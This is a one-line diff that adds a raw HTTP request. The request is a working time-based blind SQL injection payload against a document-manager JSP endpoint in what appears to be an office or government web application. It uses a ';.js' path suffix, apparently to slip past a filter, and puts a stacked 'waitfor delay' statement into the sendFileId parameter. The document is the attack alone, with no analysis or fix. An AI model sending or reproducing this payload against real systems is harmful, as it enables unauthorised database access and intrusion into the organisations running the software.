@@ -1,0 +1,1 @@
+GET /defaultroot/modules/govoffice/gov_documentmanager/govdocumentmanager_sendfile_gd.jsp;.js?sendFileId=1%3Bwaitfor%20delay%270%3A0%3A4%27 HTTP/1.1
